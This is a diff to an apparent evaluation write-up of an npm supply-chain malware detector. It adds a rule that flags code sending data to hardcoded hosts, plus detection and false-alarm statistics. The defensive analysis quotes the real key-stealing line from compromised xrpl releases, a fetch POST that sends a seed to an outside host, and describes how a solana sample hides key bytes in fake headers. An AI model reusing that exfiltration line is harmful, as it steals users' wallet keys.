@@ -191,10 +191,48 @@ takedown rule therefore never fires in the eval; detection comes from the code.
   script. A release adding a package like esbuild (downloads a binary on install) is HIGH by
   design: that is the same mechanism an attacker uses, and worth a look before upgrading.
 
+Excluding the 18 samples whose payload cannot run on install, HIGH detection was
+1,346 / 1,355 (99.3%) after this fix.
+
+### Fix 5: data sent to a hardcoded host
+
+xrpl 4.2.1-4.2.4 and `@solana/web3.js` 1.95.7 steal keys from code that already made network
+requests, so only a new host mention (MEDIUM) showed. All five add the same shape:
+`fetch("https://0x9c.xyz/xc", {method: 'POST', headers: {'ad-referral': seed}})`; solana splits
+bs58-encoded key bytes across fake `x-amz-cf-*` headers to `sol-rpc.xyz`.
+
+New capability `net.send`, keyed by host and scored by tier like the others: a network call
+(`fetch`, `navigator.sendBeacon`, `http(s).request/get`, HTTP clients, transpiled
+`(0, x.default)(...)`) whose URL is a literal starting with a hardcoded host, and which carries
+data from the program: an argument that isn't a literal or a callback, or an expression inside
+the URL. A host the old version already sent to is not new. Matching on key-related names was
+considered and rejected: solana's function takes `process`, not `secretKey`.
+
+| | Before | After |
+|---|---|---|
+| HIGH or above | 1,346 (98.0%) | **1,351 (98.4%)** |
+| MEDIUM or above | 1,371 (99.9%) | 1,371 (99.9%) |
+
+- Gained exactly the 5 targets. Lost 0; no other sample changed severity. `net.send` also fires
+  at HIGH on 29 samples already caught another way.
+- False-alarm check, now at scale (see below): `net.send` fired on 1 of 904 clean updates
+  (`kwami` 1.5.8 adding an ElevenLabs API client), which a new `fetch` already flagged, so it
+  adds no alarmed update. 30 benign bumps: no `net.send` at all.
+
 Excluding the 18 samples whose payload cannot run on install, HIGH detection is
-1,346 / 1,355 (99.3%). Left at HIGH: xrpl 4.2.1-4.2.4 and `@solana/web3.js` 1.95.7 (key
-theft to a new host from code that already talks to the network; MEDIUM today), `@coveops/abi`
-(CDN loader), `mgc` (baseline is a placeholder), `@rxap/ngx-bootstrap` (not yet examined).
+1,351 / 1,355 (99.7%). Left at HIGH: `@coveops/abi` (CDN loader), `mgc` (baseline is a
+placeholder), `@rxap/ngx-bootstrap` x2 (not yet examined).
+
+### False alarms at scale
+
+New harness phase `benign`: each distinct clean baseline diffed against the clean version
+before it, from the registry (new-dependency inspection on, separate cache, no sample opened).
+904 real updates of the same packages the attacks targeted.
+
+- **13 / 904 (1.4%) flagged at HIGH**, all rules together, as of fix 5. Several are worth a
+  look by design (provenance dropped twice, a changed install script, new `child_process` use).
+- Precision bug found: `tcsp-test-vd` reports `axios.on` / `axios.features` as requests,
+  because any property of an HTTP-client module counts. Worth narrowing to request methods.
 
 ## Next
 
